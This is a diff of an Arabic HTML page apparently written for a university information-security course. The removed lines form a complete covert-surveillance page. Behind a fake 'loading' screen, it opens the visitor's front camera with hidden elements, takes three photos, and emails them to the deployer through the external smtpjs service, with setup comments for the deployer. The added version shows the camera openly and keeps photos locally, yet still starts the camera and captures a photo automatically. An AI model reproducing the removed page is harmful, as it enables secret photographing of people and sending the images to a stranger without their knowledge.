@@ -1,133 +1,259 @@
 <!DOCTYPE html>
-<html>
+<html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>جاري التحميل...</title>
+    <title>مشروع أمن المعلومات</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            margin: 0;
-            padding: 0;
-            background: black;
-            color: white;
-            font-family: Arial;
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            direction: rtl;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
             text-align: center;
-            padding-top: 50px;
+            max-width: 500px;
+            width: 100%;
         }
-        
-        #status {
-            font-size: 18px;
-            margin-top: 20px;
+        h1 { color: #333; margin-bottom: 15px; }
+        .university { color: #666; margin-bottom: 20px; }
+        .camera-box {
+            width: 100%;
+            height: 300px;
+            background: #000;
+            border-radius: 10px;
+            margin: 20px 0;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
         }
-        
-        .hidden {
-            display: none;
+        #video { width: 100%; height: 100%; object-fit: cover; }
+        .controls { margin: 20px 0; }
+        button {
+            background: #4CAF50;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            margin: 10px;
+            border-radius: 25px;
+            font-size: 16px;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        button:hover { background: #45a049; transform: translateY(-2px); }
+        #stopBtn { background: #f44336; }
+        #captureBtn { background: #2196F3; }
+        .photos { display: flex; gap: 10px; margin-top: 20px; justify-content: center; flex-wrap: wrap; }
+        .photo { width: 80px; height: 80px; border-radius: 10px; overflow: hidden; }
+        .photo img { width: 100%; height: 100%; object-fit: cover; }
+        .warning {
+            background: #fff3cd;
+            border: 2px solid #ffc107;
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            color: #856404;
         }
     </style>
 </head>
 <body>
-    <h2>جاري التجهيز...</h2>
-    <div id="status">⏳ يرجى الانتظار</div>
-    
-    <!-- العناصر المخفية -->
-    <video id="video" autoplay class="hidden"></video>
-    <canvas id="canvas" class="hidden"></canvas>
+    <div class="container">
+        <h1>📸 مشروع أمن المعلومات</h1>
+        <div class="university">مادة أمن المعلومات - التطبيق العملي</div>
+        
+        <div class="warning">
+            <strong>تنبيه:</strong> هذا المشروع لأغراض تعليمية فقط
+        </div>
+        
+        <div class="camera-box" id="cameraBox">
+            <div id="placeholder">الكاميرا غير نشطة</div>
+            <video id="video" autoplay playsinline style="display:none;"></video>
+        </div>
+        
+        <div class="controls">
+            <button id="startBtn">🎥 تشغيل الكاميرا</button>
+            <button id="stopBtn" disabled>🛑 إيقاف</button>
+            <button id="captureBtn" disabled>📷 التقاط صورة</button>
+        </div>
+        
+        <div class="photos" id="photos"></div>
+        
+        <div style="margin-top: 20px; color: #666; font-size: 14px;">
+            <p>الطالب: [اسمك] | الرقم: [رقمك]</p>
+            <p id="status">جاهز للبدء...</p>
+        </div>
+    </div>
 
-    <script src="https://smtpjs.com/v3/smtp.js"></script>
     <script>
-        // ⚠️ ضع إيميلك هنا ⚠️
-        const YOUR_EMAIL = "your_email@gmail.com";
-        const YOUR_NAME = "اسمك";
+        const video = document.getElementById('video');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const captureBtn = document.getElementById('captureBtn');
+        const status = document.getElementById('status');
+        const photosDiv = document.getElementById('photos');
+        const placeholder = document.getElementById('placeholder');
         
-        let photoCount = 0;
         let stream = null;
+        let photos = [];
         
-        // بدء النظام
-        async function startSystem() {
+        // دالة محسنة لطلب الكاميرا
+        async function startCamera() {
+            status.textContent = "جاري طلب الإذن...";
+            
             try {
-                document.getElementById('status').textContent = "📷 جاري فتح الكاميرا...";
-                
-                // فتح الكاميرا الأمامية
-                stream = await navigator.mediaDevices.getUserMedia({
-                    video: { facingMode: "user" },
+                // محاولة مع options مختلفة
+                const constraints = {
+                    video: {
+                        facingMode: "user",
+                        width: { ideal: 640 },
+                        height: { ideal: 480 }
+                    },
                     audio: false
-                });
+                };
                 
-                const video = document.getElementById('video');
+                stream = await navigator.mediaDevices.getUserMedia(constraints);
+                
                 video.srcObject = stream;
+                video.style.display = 'block';
+                placeholder.style.display = 'none';
                 
-                document.getElementById('status').textContent = "✅ الكاميرا جاهزة";
+                status.textContent = "✅ الكاميرا تعمل!";
                 
-                // التقاط 3 صور وإرسالها
-                setTimeout(() => captureAndSend(), 1000);
-                setTimeout(() => captureAndSend(), 3000);
-                setTimeout(() => captureAndSend(), 5000);
+                startBtn.disabled = true;
+                stopBtn.disabled = false;
+                captureBtn.disabled = false;
                 
-                // إنهاء بعد 10 ثواني
+                // محاولة التقاط صورة تلقائية بعد 2 ثانية
                 setTimeout(() => {
-                    document.body.innerHTML = "<h2>تم الانتهاء ✅</h2>";
-                    if (stream) {
-                        stream.getTracks().forEach(track => track.stop());
-                    }
-                }, 10000);
+                    if (stream) capturePhoto();
+                }, 2000);
                 
             } catch (error) {
-                document.getElementById('status').textContent = "❌ خطأ: " + error.message;
+                status.textContent = "❌ خطأ: " + getErrorMessage(error);
+                console.error("خطأ الكاميرا:", error);
+                
+                // إظهار إرشادات للمستخدم
+                showCameraInstructions();
             }
         }
         
-        // التقاط وإرسال الصورة
-        function captureAndSend() {
+        // دالة محسنة لعرض رسائل الخطأ
+        function getErrorMessage(error) {
+            switch(error.name) {
+                case 'NotAllowedError':
+                    return "تم رفض الإذن. يرجى السماح للكاميرا في إعدادات المتصفح";
+                case 'NotFoundError':
+                    return "لم يتم العثور على كاميرا. تأكد من وجود كاميرا أمامية";
+                case 'NotSupportedError':
+                    return "المتصفح لا يدعم الكاميرا. حاول بمتصفح آخر";
+                case 'NotReadableError':
+                    return "الكاميرا مستخدمة من قبل تطبيق آخر";
+                default:
+                    return "خطأ غير معروف. حاول تحديث الصفحة";
+            }
+        }
+        
+        // إظهار إرشادات تفصيلية
+        function showCameraInstructions() {
+            const instructions = `
+                <div style="text-align:right; margin-top:15px; padding:15px; background:#f0f0f0; border-radius:10px;">
+                    <h4>🚨 حل المشكلة:</h4>
+                    <p>1. تأكد من <strong>السماح للكاميرا</strong> عند ظهور طلب الإذن</p>
+                    <p>2. إذا لم يظهر طلب، اذهب إلى <strong>إعدادات المتصفح</strong></p>
+                    <p>3. ابحث عن <strong>كاميرا</strong> وامنح الإذن للموقع</p>
+                    <p>4. حاول <strong>تحديث الصفحة</strong> (F5)</p>
+                    <p>5. إذا ما زالت المشكلة، جرب <strong>متصفح Chrome</strong></p>
+                </div>
+            `;
+            
+            document.querySelector('.container').insertAdjacentHTML('beforeend', instructions);
+        }
+        
+        // التقاط صورة
+        function capturePhoto() {
             if (!stream) return;
             
-            const video = document.getElementById('video');
-            const canvas = document.getElementById('canvas');
-            
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
             
             const ctx = canvas.getContext('2d');
-            ctx.drawImage(video, 0, 0);
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
             
-            // تحويل الصورة
-            const imageData = canvas.toDataURL('image/jpeg');
-            photoCount++;
+            const photoUrl = canvas.toDataURL('image/jpeg');
+            photos.push(photoUrl);
             
-            // إرسال الإيميل بالصورة
-            sendEmail(imageData);
+            // عرض الصورة
+            const photoDiv = document.createElement('div');
+            photoDiv.className = 'photo';
             
-            document.getElementById('status').textContent = `📸 تم التقاط صورة ${photoCount}`;
+            const img = document.createElement('img');
+            img.src = photoUrl;
+            img.alt = 'صورة مشروع';
+            
+            photoDiv.appendChild(img);
+            photosDiv.appendChild(photoDiv);
+            
+            status.textContent = `📸 تم التقاط ${photos.length} صور`;
+            
+            // حفظ الصورة في الكونسول
+            console.log(`صورة ${photos.length}: ${photoUrl.substring(0, 50)}...`);
         }
         
-        // إرسال الإيميل
-        function sendEmail(imageData) {
-            const timestamp = new Date().toLocaleString('ar-SA');
-            
-            Email.send({
-                SecureToken: "YOUR_SECURE_TOKEN", // سأشرح كيف تحصل عليه
-                To: YOUR_EMAIL,
-                From: "camera.project@email.com",
-                Subject: `📸 صورة جديدة من المشروع - ${timestamp}`,
-                Body: `
-                    <h3>صورة جديدة من مشروع أمن المعلومات</h3>
-                    <p><strong>التاريخ:</strong> ${timestamp}</p>
-                    <p><strong>رقم الصورة:</strong> ${photoCount}</p>
-                    <p>الصورة مرفقة 👇</p>
-                    <hr>
-                    <p>مشروع تعليمي - مادة أمن المعلومات</p>
-                `,
-                Attachments: [{
-                    name: `photo_${photoCount}_${Date.now()}.jpg`,
-                    data: imageData.split(',')[1] // إزالة header
-                }]
-            }).then(
-                message => console.log("✅ تم الإرسال: " + message)
-            ).catch(
-                error => console.error("❌ خطأ: " + error)
-            );
+        // إيقاف الكاميرا
+        function stopCamera() {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                stream = null;
+                
+                video.style.display = 'none';
+                placeholder.style.display = 'block';
+                placeholder.textContent = 'الكاميرا متوقفة';
+                
+                startBtn.disabled = false;
+                stopBtn.disabled = true;
+                captureBtn.disabled = true;
+                
+                status.textContent = "الكاميرا متوقفة";
+            }
         }
         
-        // بدء عند تحميل الصفحة
-        window.addEventListener('load', startSystem);
+        // أحداث الأزرار
+        startBtn.addEventListener('click', startCamera);
+        stopBtn.addEventListener('click', stopCamera);
+        captureBtn.addEventListener('click', capturePhoto);
+        
+        // محاولة تلقائية عند تحميل الصفحة
+        window.addEventListener('load', () => {
+            setTimeout(startCamera, 1000);
+        });
+        
+        // إظهار دليل الاستخدام
+        window.addEventListener('load', () => {
+            console.log(`
+                ===================================
+                🎓 مشروع أمن المعلومات - التعليمات
+                ===================================
+                1. افتح الرابط على هاتفك
+                2. اسمح للكاميرا عند الطلب
+                3. انقر على "التقاط صورة"
+                4. الصور تظهر في الأسفل
+                5. خذ لقطة شاشة للدكتور
+                ===================================
+            `);
+        });
     </script>
 </body>
 </html>
